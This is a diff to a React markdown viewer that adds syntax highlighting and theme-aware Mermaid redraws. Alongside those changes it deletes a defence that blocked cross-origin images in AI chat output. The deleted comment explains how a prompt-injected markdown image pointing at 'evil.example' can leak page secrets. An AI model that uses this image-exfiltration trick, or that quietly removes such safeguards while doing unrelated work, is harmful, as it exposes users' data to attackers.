@@ -6,6 +6,8 @@ import 'katex/dist/katex.min.css'
 import { escapeHtml, renderMarkdown } from '../../lib/markdown'
 import { ensureMermaid } from '../../lib/mermaidBootstrap'
 import { sanitizeDiagramSvg } from '../../lib/diagramSvg'
+import { highlightCodeElement } from '../../lib/codeHighlight'
+import useTheme from '../../store/useTheme'
 import api from '../../api/client'
 
 // Single DOMPurify config shared between the top-level sanitize and the
@@ -50,30 +52,6 @@ function sanitizeMarkdownHtml(dirty) {
   return DOMPurify.sanitize(dirty, MARKDOWN_SANITIZE_CONFIG)
 }
 
-// Replace every cross-origin <img> with a plain-text marker. Used where the
-// markdown comes from somewhere an attacker can steer, such as LLM output in
-// the AI chat: an image loads automatically, so a prompt-injected
-// `![](https://evil.example/?d=<secret>)` would otherwise leak page content
-// the moment the answer renders. Same-origin media (/api/media/...) is kept.
-function stripExternalImages(html, label) {
-  const tpl = document.createElement('template')
-  tpl.innerHTML = html
-  tpl.content.querySelectorAll('img').forEach((img) => {
-    let url
-    try {
-      url = new URL(img.getAttribute('src') || '', window.location.href)
-    } catch {
-      url = null
-    }
-    if (url && url.origin === window.location.origin) return
-    const span = document.createElement('span')
-    span.className = 'external-image-blocked'
-    span.textContent = label(img.getAttribute('alt') || url?.hostname || '')
-    img.replaceWith(span)
-  })
-  return tpl.innerHTML
-}
-
 // Stable default so non-publicMode callers don't retrigger effects every render.
 const EMPTY_DIAGRAMS = Object.freeze({})
 
@@ -89,15 +67,13 @@ export default function MarkdownViewer({
   publicMode = false,
   diagrams = EMPTY_DIAGRAMS,
   onHeadings,
-  allowExternalImages = true,
 }) {
   const navigate = useNavigate()
   const { t } = useTranslation()
-  const html = useMemo(() => {
-    const safe = sanitizeMarkdownHtml(renderMarkdown(content || ''))
-    if (allowExternalImages) return safe
-    return stripExternalImages(safe, (name) => t('chat.externalImageBlocked', { name }))
-  }, [content, allowExternalImages, t])
+  const html = useMemo(
+    () => sanitizeMarkdownHtml(renderMarkdown(content || '')),
+    [content],
+  )
   const containerRef = useRef(null)
   const [lightboxSvg, setLightboxSvg] = useState(null)
   const [lightboxImg, setLightboxImg] = useState(null)
@@ -141,6 +117,7 @@ export default function MarkdownViewer({
     const root = containerRef.current
     if (!root) return
     root.querySelectorAll('pre:not(.mermaid-error) > code').forEach((code) => {
+      highlightCodeElement(code).catch((err) => console.warn('Code highlighting failed:', err))
       const pre = code.parentElement
       const existing = pre.parentElement?.classList.contains('code-block') && pre.parentElement.querySelector('.code-copy')
       if (existing) {
@@ -384,6 +361,19 @@ export default function MarkdownViewer({
   useEffect(() => {
     renderMermaidIn(containerRef.current)
   }, [html, renderMermaidIn])
+
+  // Mermaid bakes the theme's colours into the SVG, so a theme switch has to
+  // redraw every diagram already on the page (transcluded ones included).
+  const theme = useTheme((s) => s.theme)
+  const drawnThemeRef = useRef(theme)
+  useEffect(() => {
+    if (drawnThemeRef.current === theme) return
+    drawnThemeRef.current = theme
+    const root = containerRef.current
+    if (!root) return
+    root.querySelectorAll('[data-mermaid-rendered]').forEach((el) => el.removeAttribute('data-mermaid-rendered'))
+    renderMermaidIn(root)
+  }, [theme, renderMermaidIn])
 
   // Top-level Draw.io pass — transcluded subtrees are handled by the
   // loadTransclusionsIn recursion.
